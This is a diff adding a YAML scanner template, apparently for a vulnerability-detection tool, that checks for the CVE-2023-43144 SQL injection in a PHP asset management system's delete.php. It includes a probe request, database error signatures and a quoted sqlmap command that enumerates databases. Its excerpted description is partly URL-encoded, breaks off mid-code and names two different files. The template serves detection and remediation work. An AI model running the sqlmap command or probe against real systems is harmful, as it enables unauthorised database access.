@@ -1,0 +1,148 @@
+Id:
+VulnIde: 'vuln-Tss-5817'
+Name: 'asset_management_system_project_in_php 安全漏洞 (CVE-2023-43144)'
+CVEId: 'CVE-2023-43144'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/delete.php?id=4*'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】asset_management_system_project_in_php 安全漏洞 (CVE-2023-43144)
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2023-43144%3C/p%3E
+  %3Cblockquote%3E
+  %3Cp%3E技术说明%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3EAsset Management System 1.0容易受到通过“select.php”中的“id”参数注入SQL的攻击%3C/p%3E
+  %3Cblockquote%3E
+  %3Cp%3EPoC%3C/p%3E
+  %3C/blockquote%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Esqlmap -u 'http://localhost/delete.php?id=4*' --cookie="PHPSESSID=SESSID" --dbms=MySQL --dbs --batch
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719486359255450.png" alt="image"%3E%3C/p%3E
+  %3Cblockquote%3E
+  %3Cp%3E代码审查（delete.php）%3C/p%3E
+  %3C/blockquote%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E <?php include 'core/init.php'; 
+   $id = $_GET['id']; 
+   delete_data($con,$id); 
+   header('location:home.php'); 
+  %3C/pre%3E
+  %3Cp%3E“$id”变量没有验证或清理。这意味着用户作为id参数提供的任何值都将直接用于SQL查询%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2023-43144
+  > Description
+  Assets Management System 1.0 is vulnerable to SQL injection via the `id` parameter in `delete.php`
+  > PoC
+  ```bash
+  sqlmap -u 'http://localhost/delete.php?id=4*' --cookie="PHPSESSID=SESSID" --dbms=MySQL --dbs --batch
+  ```
+  ![alt text](https://github.com/Pegasus0xx/CVE-2023-43144/blob/main/PoC.png?raw=true)
+  > Code review (delete.php)
+  ```php
+   <?php include 'core/init.php'; 
+    
+   $id =
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-10423）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110423
+  https://github.com/Pegasus0xx/CVE-2023-43144
+  https://github.com/Pegasus0xx/CVE-2023-43144/blob/main/PoC.png?raw=true
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: asset_management_system_project_in_php 安全漏洞 (CVE-2023-43144)
+    Description: |
+      【语料描述】asset_management_system_project_in_php 安全漏洞 (CVE-2023-43144)
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2023-43144%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3E技术说明%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3EAsset Management System 1.0容易受到通过“select.php”中的“id”参数注入SQL的攻击%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3EPoC%3C/p%3E
+      %3C/blockquote%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Esqlmap -u 'http://localhost/delete.php?id=4*' --cookie="PHPSESSID=SESSID" --dbms=MySQL --dbs --batch
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719486359255450.png" alt="image"%3E%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3E代码审查（delete.php）%3C/p%3E
+      %3C/blockquote%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E <?php include 'core/init.php'; 
+       $id = $_GET['id']; 
+       delete_data($con,$id); 
+       header('location:home.php'); 
+      %3C/pre%3E
+      %3Cp%3E“$id”变量没有验证或清理。这意味着用户作为id参数提供的任何值都将直接用于SQL查询%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2023-43144
+      > Description
+      Assets Management System 1.0 is vulnerable to SQL injection via the `id` parameter in `delete.php`
+      > PoC
+      ```bash
+      sqlmap -u 'http://localhost/delete.php?id=4*' --cookie="PHPSESSID=SESSID" --dbms=MySQL --dbs --batch
+      ```
+      ![alt text](https://github.com/Pegasus0xx/CVE-2023-43144/blob/main/PoC.png?raw=true)
+      > Code review (delete.php)
+      ```php
+       <?php include 'core/init.php'; 
+        
+       $id =
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-10423）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-10423)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-10423). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
